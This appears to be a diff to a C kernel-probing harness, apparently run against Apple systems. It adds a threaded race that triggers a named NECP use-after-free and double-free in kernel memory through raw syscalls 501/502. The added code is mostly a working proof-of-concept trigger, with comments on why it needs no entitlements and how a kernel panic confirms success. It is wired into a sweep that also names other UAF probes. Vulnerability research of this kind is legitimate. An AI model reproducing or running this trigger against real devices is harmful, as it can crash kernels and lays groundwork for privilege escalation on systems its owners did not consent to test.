@@ -1818,6 +1818,157 @@ static void decmpfs_rsrc_fuzz5(void)
     sum_line("rsrcfz5: done att=%d - chunk512 leak amplification", n);
 }
 
+// ===== NECP CVE-2026-43778: necp_client_flow_registration dual-free UAF =====
+// Fixed in 18.7.10. Two free paths race on the same object:
+//   REMOVE_FLOW: unlinks flow_registration from fd+global RB trees under
+//     NECP_FD_LOCK, drops it, then destroys it under NECP_CLIENT_LOCK.
+//   REMOVE: unlinks every flow of the client from fd+global trees under
+//     NECP_FD_LOCK, drops it, then necp_destroy_client() frees ALL
+//     registrations still linked in client->flow_registrations.
+// If REMOVE_FLOW wins the fd unlink but loses the client lock to
+// necp_destroy_client, it reads/writes/frees an already-freed
+// registration -> UAF + double-free in kalloc zone.
+// Reachable via syscalls 501/502 with no entitlements (own clients only).
+// A kernel panic on hit still confirms the trigger.
+#define NECP_ACT_ADD          1
+#define NECP_ACT_REMOVE       2
+#define NECP_ACT_ADD_FLOW     17
+#define NECP_ACT_REMOVE_FLOW  18
+#define NECP_PARAM_FLAGS      250   // u_int32_t flags TLV, value 0
+#define SYS_NECP_OPEN         501
+#define SYS_NECP_CLIENT_ACT   502
+
+struct necp_add_flow_req {
+    uint8_t  agent_uuid[16];
+    uint8_t  registration_id[16];   // kernel writes new flow id here
+    uint16_t flags;                 // NECP_CLIENT_FLOW_FLAGS_* = 0
+    uint16_t stats_request_count;   // 0
+    uint8_t  stats_requests[20];    // one empty necp_client_flow_stats slot
+} __attribute__((packed));          // = necp_client_add_flow_default (56B)
+
+typedef struct {
+    int fd;
+    uint8_t id[16];
+    volatile int *go;
+    int rc;
+} necp_race_t;
+
+static void *necp_thr_flow(void *arg)
+{
+    necp_race_t *r = (necp_race_t *)arg;
+    while (!*r->go) { }
+    r->rc = (int)syscall(SYS_NECP_CLIENT_ACT, r->fd, NECP_ACT_REMOVE_FLOW,
+                         r->id, 16, NULL, 0);
+    return NULL;
+}
+
+static void *necp_thr_client(void *arg)
+{
+    necp_race_t *r = (necp_race_t *)arg;
+    while (!*r->go) { }
+    r->rc = (int)syscall(SYS_NECP_CLIENT_ACT, r->fd, NECP_ACT_REMOVE,
+                         r->id, 16, NULL, 0);
+    return NULL;
+}
+
+static void necp_uaf_probe(void)
+{
+    printf("[i] necp: CVE-2026-43778 dual-free probe start\n");
+    int fd = (int)syscall(SYS_NECP_OPEN, 0);
+    if (fd < 0) {
+        printf("[i] necp: open errno=%d - syscall blocked\n", errno);
+        sum_line("necp: necp_open blocked errno=%d", errno);
+        return;
+    }
+    printf("[i] necp: fd=%d\n", fd);
+
+    // sanity: ADD one client with a single FLAGS=0 TLV (9 bytes)
+    uint8_t params[9] = { NECP_PARAM_FLAGS, 4,0,0,0, 0,0,0,0 };
+    uint8_t cid[16]; memset(cid, 0, sizeof(cid));
+    int rc = (int)syscall(SYS_NECP_CLIENT_ACT, fd, NECP_ACT_ADD,
+                          cid, sizeof(cid), params, sizeof(params));
+    printf("[i] necp: ADD rc=%d errno=%d\n", rc, errno);
+    if (rc != 0) {
+        sum_line("necp: ADD failed rc=%d errno=%d", rc, errno);
+        close(fd);
+        return;
+    }
+
+    // sanity: ADD_FLOW returns a flow registration id
+    struct necp_add_flow_req fa; memset(&fa, 0, sizeof(fa));
+    rc = (int)syscall(SYS_NECP_CLIENT_ACT, fd, NECP_ACT_ADD_FLOW,
+                      cid, sizeof(cid), &fa, sizeof(fa));
+    printf("[i] necp: ADD_FLOW rc=%d errno=%d fid9=%02x\n", rc, errno,
+           rc == 0 ? fa.registration_id[9] : 0);
+    if (rc == 0) {
+        // cleanup sanity client+flow
+        syscall(SYS_NECP_CLIENT_ACT, fd, NECP_ACT_REMOVE_FLOW,
+                fa.registration_id, 16, NULL, 0);
+        syscall(SYS_NECP_CLIENT_ACT, fd, NECP_ACT_REMOVE, cid, 16, NULL, 0);
+    } else {
+        sum_line("necp: ADD_FLOW failed rc=%d errno=%d - probe dead", rc, errno);
+        close(fd);
+        return;
+    }
+
+    // race loop: client + K flows, then REMOVE_FLOW x2 vs REMOVE
+    const int K = 12;
+    const int ITERS = 800;
+    int ok_add = 0, ok_flow = 0;
+    int rc_flow0 = 0, rc_flow1 = 0, rc_rem = 0;
+    volatile int go = 0;
+
+    for (int it = 0; it < ITERS; it++) {
+        uint8_t c[16]; memset(c, 0, sizeof(c));
+        rc = (int)syscall(SYS_NECP_CLIENT_ACT, fd, NECP_ACT_ADD,
+                          c, sizeof(c), params, sizeof(params));
+        if (rc != 0) { printf("[i] necp: iter%d ADD rc=%d errno=%d\n", it, rc, errno); break; }
+        ok_add++;
+
+        uint8_t fids[8][16]; int nf = 0;
+        for (int k = 0; k < K && nf < 8; k++) {
+            struct necp_add_flow_req r; memset(&r, 0, sizeof(r));
+            rc = (int)syscall(SYS_NECP_CLIENT_ACT, fd, NECP_ACT_ADD_FLOW,
+                              c, sizeof(c), &r, sizeof(r));
+            if (rc != 0) break;
+            memcpy(fids[nf++], r.registration_id, 16);
+        }
+        ok_flow += nf;
+        if (nf < 2) {
+            syscall(SYS_NECP_CLIENT_ACT, fd, NECP_ACT_REMOVE, c, 16, NULL, 0);
+            continue;
+        }
+
+        necp_race_t a = { fd, {0}, &go, 0 };
+        necp_race_t b = { fd, {0}, &go, 0 };
+        necp_race_t d = { fd, {0}, &go, 0 };
+        memcpy(a.id, fids[nf-1], 16);
+        memcpy(b.id, fids[nf-2], 16);
+        memcpy(d.id, c, 16);
+        pthread_t ta, tb, td;
+        go = 0;
+        pthread_create(&ta, NULL, necp_thr_flow, &a);
+        pthread_create(&tb, NULL, necp_thr_flow, &b);
+        pthread_create(&td, NULL, necp_thr_client, &d);
+        go = 1;
+        pthread_join(ta, NULL);
+        pthread_join(tb, NULL);
+        pthread_join(td, NULL);
+        if (a.rc == 0) rc_flow0++;
+        if (b.rc == 0) rc_flow1++;
+        if (d.rc == 0) rc_rem++;
+        if ((it % 100) == 99)
+            printf("[i] necp: it=%d adds=%d flows=%d rf0=%d rf1=%d rm=%d\n",
+                   it + 1, ok_add, ok_flow, rc_flow0, rc_flow1, rc_rem);
+    }
+
+    printf("[i] necp: done iters=%d adds=%d flows=%d rf0=%d rf1=%d rm=%d\n",
+           ITERS, ok_add, ok_flow, rc_flow0, rc_flow1, rc_rem);
+    sum_line("necp: dual-free race done adds=%d flows=%d rf=%d/%d rm=%d - PANIC=hit",
+             ok_add, ok_flow, rc_flow0, rc_flow1, rc_rem);
+    close(fd);
+}
+
 // ===== AppleKeyStore selector fuzz =====
 // census: all 8 types OPEN; sel0/sel1 return kr=0 on zeroed 128B struct.
 // Not gated - driver parses input. Fuzz struct sizes + scalar combos,
@@ -1999,6 +2150,7 @@ static void keystore_probe(void)
         SWEEP_PHASE(iosurface_accel_recon); // 64760 IOSurfaceAccelerator kernel state leak
         SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - BEFORE fuzz wedges queue
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
+        SWEEP_PHASE(necp_uaf_probe);    // 43778 NECP flow_registration dual-free race - LAST, may panic
 #undef SWEEP_PHASE
         sum_line("=== SWEEP COMPLETE - kernel alive ===");
         printf("[i] AVETest: slim sweep finished\n");
